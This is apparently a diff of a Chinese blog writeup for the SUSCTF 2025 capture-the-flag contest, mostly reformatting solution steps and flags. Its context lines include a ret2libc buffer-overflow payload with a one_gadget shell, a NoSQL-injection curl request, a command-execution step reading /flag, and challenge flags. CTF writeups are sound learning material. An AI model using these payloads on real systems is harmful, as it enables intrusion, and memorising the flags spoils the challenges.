@@ -3,7 +3,7 @@ title: SUSCTF2025 Writeup
 date: 2025-10-07 00:00:00
 updated: 2025-12-22 22:30:00
 slug: SUSCTF2025-wp-Rekjo
-author: bryobryo
+author: Bryo
 categories: [competitions]
 tags: [SUSCTF, CTF]
 toc: true
@@ -30,7 +30,7 @@ Tools:先下载题目的eternalblue.pcap，还有必备工具Wireshark
 
 显示了 192.168.234.129 与 172.20.40.8 的 SMB 通信
 
-``` text
+```text
 flag:susctf{192.168.234.129_172.20.40.8}
 ```
 
@@ -99,7 +99,7 @@ print("拼接结果：", ''.join(results))
 
 Step2:crc碰撞
 
-得到flag：susctf{Congr@tul@t1ons_4or_2b1t_CRC_Cr@ck!!}
+得到flag：`susctf{Congr@tul@t1ons_4or_2b1t_CRC_Cr@ck!!}`
 
 (当时不知道为什么漏了su，su是我自己补的……输出的时候前面只有sctf)
 
@@ -129,7 +129,9 @@ But……换了个格式就秒了？？？一句话的事儿（bushi）
 
 ### ez_osint
 
-![SUSCTF 原稿截图 59](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image58.png)首先解压zip得到任务：
+![SUSCTF 原稿截图 59](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image58.png)
+
+首先解压zip得到任务：
 
 肉眼查看flower.jpg 未得到有用信息
 
@@ -488,7 +490,7 @@ print(f"完整flag: susctf{{{flag1_bytes.hex()}{flag2_bytes.hex()}}}")
 
 Step3：代码实现
 
-得到：susctf{ModU1ar_ma9iC!504b0304}
+得到：`susctf{ModU1ar_ma9iC!504b0304}`
 
 ### seed
 
@@ -506,7 +508,11 @@ Step3：代码实现
 pip install nc
 ```
 
-![SUSCTF 原稿截图 23](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image23.png)![SUSCTF 原稿截图 24](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image24.png)输入136，如果错误就等到136正确为止，逐次尝试。 **Keep patient!**
+![SUSCTF 原稿截图 23](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image23.png)
+
+![SUSCTF 原稿截图 24](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image24.png)
+
+输入136，如果错误就等到136正确为止，逐次尝试。 **Keep patient!**
 
 ### 小e
 
@@ -577,11 +583,13 @@ ls
 cat /flag
 ```
 
-得到<span class="mark">susctf{5laY_7he_Drag0n_c65ee0b699c7}</span>
+得到<span class="mark">`susctf{5laY_7he_Drag0n_c65ee0b699c7}`</span>
 
 ### login
 
 刚开始做其实感觉有点一头雾水，先安装好WSL，这是必要的环境。
+
+**Step 1：IDA 查看 main 函数**
 
 ```c
 __int64 __fastcall main(__int64 a1, char **a2, char **a3)
@@ -605,17 +613,19 @@ __int64 __fastcall main(__int64 a1, char **a2, char **a3)
 }
 ```
 
-Step1:IDA查看main函数，反汇编查看代码
-
 发现username存在<span class="mark">栈溢出</span>漏洞！
 
-<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:940.8765599999999/331.741;margin:1rem 0"><img src="/images/wp-drafts/SUSCTF2025-wp-Rekjo/image27.png" alt="SUSCTF 原稿截图 27" style="position:absolute;max-width:none;width:99.48170034122224%;left:-0.0%;top:-0.0%" /></span>Step2:查看一些基本信息
+**Step 2：查看基本信息**
+
+<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:940.8765599999999/331.741;margin:1rem 0"><img src="/images/wp-drafts/SUSCTF2025-wp-Rekjo/image27.png" alt="SUSCTF 原稿截图 27" style="position:absolute;max-width:none;width:99.48170034122224%;left:-0.0%;top:-0.0%" /></span>
 
 <span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:936.0/295.90732;margin:1rem 0"><img src="/images/wp-drafts/SUSCTF2025-wp-Rekjo/image27.png" alt="SUSCTF 原稿截图 28" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-112.22861266155903%" /></span>
 
-Step3:计算偏移量
+**Step 3：计算偏移量**
 
 ![SUSCTF 原稿截图 29](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image28.png)
+
+**Step 4：首次触发栈溢出，泄露地址**
 
 ```python
 payload1 = b'A' * 0x78
@@ -625,18 +635,14 @@ payload1 += p64(puts_plt)   # 0x401090
 payload1 += p64(main_addr)  # 0x40123B
 ```
 
-Step4:首次触发栈溢出，泄露地址
-
-计算libc基址
+计算 libc 基址：
 
 ```python
 leak = u64(p.recvline()[:6].ljust(8, b'\x00'))
 libc_base = leak - libc.symbols['puts']
 ```
 
-：
-
-阶段 3：使用 `one_gadget` 获取 shell。
+**Step 5：使用 one_gadget 获取 shell**
 
 ```python
 one_gadget = libc_base + 0xe3b01  # 或其他可用的偏移
@@ -644,9 +650,7 @@ payload2 = b'B' * 0x78
 payload2 += p64(one_gadget)
 ```
 
-Step5:使用one_gadget——关键工具
-
-获得flag：susctf{L0g1n_F7oM_1ibC_9b4299d53853}
+获得flag：`susctf{L0g1n_F7oM_1ibC_9b4299d53853}`
 
 注：思路构建：[pwn知识——ret2libc - Falling_Dusk - 博客园](https://www.cnblogs.com/falling-dusk/p/17856141.html)
 
@@ -751,7 +755,9 @@ pwn： 文件格式 elf64-x86-64
 Contents of section .rodata: ( ……省略)
 ```
 
-![SUSCTF 原稿截图 37](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image36.png)Deep Seek认为找到了关键字符串：
+![SUSCTF 原稿截图 37](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image36.png)
+
+Deep Seek认为找到了关键字符串：
 
 Step7：确认flag位置
 
@@ -805,7 +811,7 @@ import os
 print(os.popen("cat /flag").read())
 ```
 
-得到：susctf{CG1_7rav3rsal_2_RCE_323a6b6720cb}
+得到：`susctf{CG1_7rav3rsal_2_RCE_323a6b6720cb}`
 
 注：过程看起来轻松，其实一点也不~……一开始那个服务器操作次数太多了，缓存没有刷新，反复尝试都没成功；最后换了一个新的服务器才成功了。
 
@@ -817,7 +823,7 @@ print(os.popen("cat /flag").read())
 
 写好一个POP链，直接读取flag.正常的话应该会得到……
 
-``` text
+```text
 susctf{congrats!!!_you_get_f4ke_flag}
 ```
 
@@ -972,7 +978,7 @@ curl -X POST http://106.14.191.23:51289/login \
 -d '{"username": {"$ne": "admin"}, "password": {"$ne": null}}'
 ```
 
-得到flag: susctf{SQLi_In_N0sql_aa0002171093}
+得到flag: `susctf{SQLi_In_N0sql_aa0002171093}`
 
 ## Reverse
 
@@ -982,7 +988,9 @@ curl -X POST http://106.14.191.23:51289/login \
 
 看一看程序在说什么~发现是个看似不难的数学问题
 
-![SUSCTF 原稿截图 49](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image48.png)反复确认算式的要求是什么：
+![SUSCTF 原稿截图 49](/images/wp-drafts/SUSCTF2025-wp-Rekjo/image48.png)
+
+反复确认算式的要求是什么：
 
 在这一点上还是豆包靠谱……就被某deep seek坑惨了呜呜呜
 
@@ -1149,7 +1157,7 @@ flag = flag_bytes.decode('ascii')
 print(flag)
 ```
 
-得到flag：susctf{X0r_4nd_m3mcmp_ftw}
+得到flag：`susctf{X0r_4nd_m3mcmp_ftw}`
 
 ### hiandroid
 
@@ -1211,7 +1219,7 @@ cat res_v9_0792.xml | grep -a "ctf"
 
 呃这就出来了……
 
-<span class="mark">susctf-318 susctf{h1dd3n_1n_4ndr01d_l4y0ut}A出题人把flag隐藏了所以你现在看不见它</span>
+<span class="mark">susctf-318 `susctf{h1dd3n_1n_4ndr01d_l4y0ut}`A出题人把flag隐藏了所以你现在看不见它</span>
 
 我一开始还怕像某个不好的出题人一样，搞个假flag呢~抱着试一试的心态，竟然就通过了hhh
 
@@ -1229,6 +1237,6 @@ print(obj)
 
 几秒的事儿，这是真的“秒”了
 
-``` text
+```text
 susctf{1m_P1ckl3d_uWu}
 ```
